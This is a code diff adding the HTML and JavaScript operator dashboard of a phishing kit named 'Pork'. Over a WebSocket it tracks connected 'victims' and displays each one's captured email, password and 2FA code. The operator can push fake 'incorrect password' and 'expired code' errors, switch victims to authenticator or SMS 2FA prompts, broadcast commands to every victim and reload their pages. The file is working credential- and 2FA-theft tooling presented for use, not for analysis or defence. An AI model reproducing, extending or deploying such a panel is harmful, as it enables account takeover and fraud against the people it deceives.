@@ -1,0 +1,332 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Pork — Dashboard</title>
+<style>
+  :root {
+    --bg:#0b1020; --panel:#141a2e; --panel-2:#1b2340; --border:#28314d;
+    --text:#e6ecff; --muted:#8a95b8; --accent:#3b82f6; --accent-2:#60a5fa;
+    --ok:#10b981; --warn:#f59e0b; --danger:#ef4444;
+  }
+  * { box-sizing:border-box; }
+  html,body { background:var(--bg); color:var(--text); margin:0; padding:0;
+    font-family: ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, sans-serif; font-size:14px; }
+  a { color:var(--accent-2); }
+  header { display:flex; align-items:center; justify-content:space-between;
+    padding:14px 22px; background:var(--panel); border-bottom:1px solid var(--border); }
+  header strong { font-size:16px; letter-spacing:0.02em; }
+  header .tag { font-size:12px; color:var(--muted); margin-left:10px; }
+  header .ws { font-size:12px; color:var(--muted); display:flex; align-items:center; gap:6px; }
+  .dot { width:8px; height:8px; border-radius:50%; background:var(--muted); display:inline-block; }
+  .dot.ok { background:var(--ok); }
+  .layout { display:grid; grid-template-columns: 300px 1fr; min-height: calc(100vh - 54px); }
+  nav { background:var(--panel); border-right:1px solid var(--border); padding:16px; overflow-y:auto; }
+  nav h2 { font-size:11px; letter-spacing:0.12em; color:var(--muted); text-transform:uppercase; margin:0 0 10px; }
+  .victim { display:block; width:100%; text-align:left; padding:10px 12px; border-radius:10px;
+    cursor:pointer; border:1px solid transparent; background:transparent; color:inherit; margin-bottom:6px; font:inherit; }
+  .victim:hover { background:var(--panel-2); }
+  .victim.active { background:var(--panel-2); border-color:var(--accent); }
+  .victim .id { font-weight:600; }
+  .victim .sub { color:var(--muted); font-size:12px; margin-top:3px; word-break:break-all; }
+  .empty { color:var(--muted); font-size:13px; padding:12px; text-align:center; }
+  main { padding:22px; overflow-y:auto; }
+  .status { background:var(--panel); border:1px solid var(--border); border-radius:14px; padding:16px; margin-bottom:18px; }
+  .status .row { display:flex; align-items:center; justify-content:space-between; margin-bottom:12px; }
+  .status h3 { margin:0; font-size:15px; }
+  .status .url { color:var(--muted); font-size:12px; margin-top:2px; word-break:break-all; }
+  dl.kv { display:grid; grid-template-columns: 140px 1fr; gap:6px 16px; margin:0; }
+  dl.kv dt { color:var(--muted); }
+  dl.kv dd { margin:0; font-family: ui-monospace, SFMono-Regular, Menlo, monospace; word-break:break-all; }
+  .group { background:var(--panel); border:1px solid var(--border); border-radius:14px; padding:16px; margin-bottom:14px; }
+  .group h3 { margin:0 0 12px; font-size:11px; letter-spacing:0.12em; color:var(--muted); text-transform:uppercase; }
+  .btns { display:flex; flex-wrap:wrap; gap:8px; }
+  .custom { display:flex; gap:8px; margin-top:10px; }
+  .custom input { flex:1 1 auto; min-width:0; background:var(--panel-2); color:var(--text);
+    border:1px solid var(--border); border-radius:8px; padding:8px 10px; font:inherit; }
+  button.act { padding:9px 13px; border-radius:9px; border:1px solid var(--border); background:var(--panel-2);
+    color:var(--text); font:inherit; cursor:pointer; }
+  button.act:hover { border-color:var(--accent); }
+  button.primary { background:var(--accent); border-color:var(--accent); color:white; }
+  button.primary:hover { background:#2563eb; border-color:#2563eb; }
+  button.danger { background:transparent; border-color:#64212a; color:#fda4af; }
+  button.danger:hover { background:#3b0d13; }
+  .events { background:#0a0f1e; border:1px solid var(--border); border-radius:10px; padding:10px;
+    max-height:260px; overflow:auto; font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size:12px; }
+  .events .line { padding:3px 0; border-bottom:1px dashed rgba(255,255,255,0.05); white-space:pre-wrap; }
+  .events .line:last-child { border-bottom:0; }
+  .events .t { color:var(--muted); margin-right:8px; }
+  .events .n { color:var(--accent-2); margin-right:8px; }
+  .broadcast-chip { background:var(--panel-2); border:1px dashed var(--border); border-radius:10px;
+    padding:8px 10px; margin-bottom:10px; font-size:12px; color:var(--muted); cursor:pointer; }
+  .broadcast-chip.active { border-style:solid; border-color:var(--warn); color:var(--warn); }
+</style>
+</head>
+<body>
+
+<header>
+  <div>
+    <strong>Pork</strong><span class="tag">control panel</span>
+  </div>
+  <div class="ws"><span id="wsDot" class="dot"></span><span id="wsText">connecting…</span></div>
+</header>
+
+<div class="layout">
+  <nav>
+    <h2>Connected (<span id="count">0</span>)</h2>
+    <button id="allChip" class="broadcast-chip" title="Send all actions to every connected victim">Broadcast to all</button>
+    <div id="list"><div class="empty">No victims connected</div></div>
+  </nav>
+
+  <main>
+    <div id="noSel" class="empty">Select a victim (or Broadcast to all) to send commands.</div>
+
+    <div id="panel" style="display:none">
+      <div class="status">
+        <div class="row">
+          <div>
+            <h3 id="selId"></h3>
+            <div class="url" id="selUrl"></div>
+          </div>
+          <div style="color:var(--muted); font-size:12px;" id="selJoined"></div>
+        </div>
+        <dl class="kv">
+          <dt>Screen</dt>      <dd id="sScreen">—</dd>
+          <dt>Email</dt>       <dd id="sEmail">—</dd>
+          <dt>Password</dt>    <dd id="sPass">—</dd>
+          <dt>2FA code</dt>    <dd id="sCode">—</dd>
+          <dt>Remember device</dt><dd id="sRem">—</dd>
+        </dl>
+      </div>
+
+      <div class="group">
+        <h3>Credentials screen</h3>
+        <div class="btns">
+          <button class="act" data-action="show_credentials">Show login page</button>
+          <button class="act danger" data-action="show_login_error">Show "Incorrect email or password"</button>
+          <button class="act" data-action="clear_login_error">Clear error</button>
+          <button class="act" data-action="set_login_loading">Show login spinner</button>
+          <button class="act" data-action="set_login_loading" data-args='{"off":true}'>Hide login spinner</button>
+        </div>
+        <div class="custom">
+          <input type="text" id="loginMsg" placeholder='Custom login error message (optional)'>
+          <button class="act danger" data-send="custom_login_error">Show custom</button>
+        </div>
+      </div>
+
+      <div class="group">
+        <h3>Swap to 2FA page</h3>
+        <div class="btns">
+          <button class="act primary" data-action="show_2fa_auth">Authenticator</button>
+          <button class="act primary" data-action="show_2fa_sms">SMS</button>
+          <button class="act primary" data-action="show_2fa_block_auth">Authenticator (block suspicious login)</button>
+          <button class="act primary" data-action="show_2fa_block_sms">SMS (block suspicious login)</button>
+        </div>
+      </div>
+
+      <div class="group">
+        <h3>2FA messages &amp; loading</h3>
+        <div class="btns">
+          <button class="act danger" data-action="show_2fa_error">Show "Expired or incorrect code"</button>
+          <button class="act" data-action="show_2fa_incomplete">Show "Enter all 6 digits"</button>
+          <button class="act" data-action="clear_2fa_error">Clear 2FA error</button>
+          <button class="act" data-action="set_2fa_loading">Show 2FA spinner</button>
+          <button class="act" data-action="set_2fa_loading" data-args='{"off":true}'>Hide 2FA spinner</button>
+        </div>
+        <div class="custom">
+          <input type="text" id="tfaMsg" placeholder='Custom 2FA error message (optional)'>
+          <button class="act danger" data-send="custom_tfa_error">Show custom</button>
+        </div>
+      </div>
+
+      <div class="group">
+        <h3>Other</h3>
+        <div class="btns">
+          <button class="act" data-action="set_remember_device" data-args='{"checked":true}'>Check "Remember device"</button>
+          <button class="act" data-action="set_remember_device" data-args='{"checked":false}'>Uncheck "Remember device"</button>
+          <button class="act" data-action="reload">Reload victim page</button>
+        </div>
+      </div>
+
+      <div class="group">
+        <h3>Events from victim</h3>
+        <div id="events" class="events"></div>
+      </div>
+    </div>
+  </main>
+</div>
+
+<script>
+(function(){
+  var proto = location.protocol === 'https:' ? 'wss:' : 'ws:';
+  var WS_URL = proto + '//' + location.host + '?role=dashboard';
+  var ws = null, reconnectTimer = null;
+  var victims = Object.create(null);  // id -> { status, joinedAt }
+  var selectedId = null;              // victim id, or '*' for broadcast
+  var eventsByVictim = Object.create(null);
+
+  // ----- WS -----
+  function setWsState(ok, text){
+    var dot = document.getElementById('wsDot');
+    var t   = document.getElementById('wsText');
+    dot.classList.toggle('ok', !!ok);
+    t.textContent = text;
+  }
+  function connect(){
+    setWsState(false, 'connecting…');
+    ws = new WebSocket(WS_URL);
+    ws.onopen = function(){ setWsState(true, 'connected'); };
+    ws.onclose = function(){
+      setWsState(false, 'disconnected');
+      if (reconnectTimer) return;
+      reconnectTimer = setTimeout(function(){ reconnectTimer = null; connect(); }, 2000);
+    };
+    ws.onmessage = function(ev){
+      var m; try { m = JSON.parse(ev.data); } catch(_) { return; }
+      if (!m) return;
+      switch (m.type) {
+        case 'victims':
+          victims = Object.create(null);
+          m.victims.forEach(function(v){ victims[v.id] = { status:v.status, joinedAt:v.joinedAt }; });
+          renderList(); renderPanel();
+          break;
+        case 'victim_joined':
+          victims[m.id] = { status:m.status, joinedAt:m.joinedAt };
+          renderList();
+          break;
+        case 'victim_left':
+          delete victims[m.id];
+          if (selectedId === m.id) { selectedId = null; renderPanel(); }
+          renderList();
+          break;
+        case 'victim_status':
+          if (victims[m.id]) { victims[m.id].status = m.status; }
+          else               { victims[m.id] = { status:m.status }; }
+          renderList();
+          if (selectedId === m.id) renderPanel();
+          break;
+        case 'victim_event':
+          if (!eventsByVictim[m.id]) eventsByVictim[m.id] = [];
+          eventsByVictim[m.id].unshift({ at:m.at, event:m.event, data:m.data });
+          if (eventsByVictim[m.id].length > 200) eventsByVictim[m.id].length = 200;
+          if (selectedId === m.id) renderEvents();
+          break;
+      }
+    };
+  }
+  function send(action, args){
+    if (!selectedId) { toast('Pick a victim (or "Broadcast to all") first'); return; }
+    if (!ws || ws.readyState !== 1) { toast('Not connected to server'); return; }
+    ws.send(JSON.stringify({ type:'command', targetId:selectedId, action:action, args:args||{} }));
+  }
+
+  // ----- UI -----
+  function fmtWhen(ts){
+    if (!ts) return '';
+    var d = new Date(ts);
+    return d.toLocaleTimeString();
+  }
+  function renderList(){
+    var ids = Object.keys(victims);
+    document.getElementById('count').textContent = ids.length;
+    var host = document.getElementById('list');
+    if (ids.length === 0) { host.innerHTML = '<div class="empty">No victims connected</div>'; return; }
+    host.innerHTML = '';
+    ids.sort().forEach(function(id){
+      var s = (victims[id] && victims[id].status) || {};
+      var btn = document.createElement('button');
+      btn.className = 'victim' + (id === selectedId ? ' active' : '');
+      btn.innerHTML = '<div class="id">'+id+'</div>'+
+                      '<div class="sub">'+esc(s.email || '(no email)')+' · '+esc(s.screen || '?')+'</div>';
+      btn.onclick = function(){ selectedId = id; renderList(); renderPanel(); };
+      host.appendChild(btn);
+    });
+    document.getElementById('allChip').classList.toggle('active', selectedId === '*');
+  }
+  function renderPanel(){
+    var panel = document.getElementById('panel');
+    var no    = document.getElementById('noSel');
+    if (selectedId === '*') {
+      panel.style.display = '';
+      no.style.display = 'none';
+      document.getElementById('selId').textContent = 'All victims';
+      document.getElementById('selUrl').textContent = Object.keys(victims).length + ' connected — commands go to every one.';
+      document.getElementById('selJoined').textContent = '';
+      ['sScreen','sEmail','sPass','sCode','sRem'].forEach(function(id){ document.getElementById(id).textContent = '—'; });
+      document.getElementById('events').innerHTML = '';
+      return;
+    }
+    if (!selectedId || !victims[selectedId]) { panel.style.display='none'; no.style.display=''; return; }
+    panel.style.display = ''; no.style.display = 'none';
+    var v = victims[selectedId];
+    var s = v.status || {};
+    document.getElementById('selId').textContent = selectedId;
+    document.getElementById('selUrl').textContent = s.url || '';
+    document.getElementById('selJoined').textContent = v.joinedAt ? ('joined ' + fmtWhen(v.joinedAt)) : '';
+    document.getElementById('sScreen').textContent = s.screen || '—';
+    document.getElementById('sEmail').textContent  = s.email  || '—';
+    document.getElementById('sPass').textContent   = s.password || (s.hasPassword ? '(set)' : '—');
+    document.getElementById('sCode').textContent   = s.code    || '—';
+    document.getElementById('sRem').textContent    = s.remember ? 'yes' : 'no';
+    renderEvents();
+  }
+  function renderEvents(){
+    var box = document.getElementById('events');
+    var list = eventsByVictim[selectedId] || [];
+    if (list.length === 0) { box.innerHTML = '<div class="line" style="color:var(--muted)">no events yet</div>'; return; }
+    box.innerHTML = list.map(function(e){
+      return '<div class="line"><span class="t">'+fmtWhen(e.at)+'</span>'+
+             '<span class="n">'+esc(e.event)+'</span>'+
+             esc(JSON.stringify(e.data||{}))+'</div>';
+    }).join('');
+  }
+  function esc(x){ return String(x==null?'':x).replace(/[&<>"]/g, function(c){ return ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'})[c]; }); }
+
+  // toast
+  var toastEl = null, toastTimer = null;
+  function toast(msg){
+    if (!toastEl) {
+      toastEl = document.createElement('div');
+      toastEl.style.cssText = 'position:fixed;bottom:20px;left:50%;transform:translateX(-50%);background:#1b2340;color:#e6ecff;padding:10px 16px;border-radius:10px;border:1px solid #28314d;font-size:13px;z-index:1000;box-shadow:0 10px 30px rgba(0,0,0,0.4)';
+      document.body.appendChild(toastEl);
+    }
+    toastEl.textContent = msg;
+    toastEl.style.display = '';
+    clearTimeout(toastTimer);
+    toastTimer = setTimeout(function(){ toastEl.style.display = 'none'; }, 2200);
+  }
+
+  // button clicks
+  document.addEventListener('click', function(e){
+    var b = e.target.closest('button[data-action], button[data-send], #allChip');
+    if (!b) return;
+
+    if (b.id === 'allChip') {
+      selectedId = (selectedId === '*') ? null : '*';
+      renderList(); renderPanel();
+      return;
+    }
+    if (b.dataset.action) {
+      var args = {};
+      if (b.dataset.args) { try { args = JSON.parse(b.dataset.args); } catch(_){} }
+      send(b.dataset.action, args);
+      return;
+    }
+    if (b.dataset.send === 'custom_login_error') {
+      var m = document.getElementById('loginMsg').value.trim();
+      send('show_login_error', m ? { message: m } : {});
+      return;
+    }
+    if (b.dataset.send === 'custom_tfa_error') {
+      var m2 = document.getElementById('tfaMsg').value.trim();
+      send('show_2fa_error', m2 ? { message: m2 } : {});
+      return;
+    }
+  });
+
+  connect();
+})();
+</script>
+</body>
+</html>
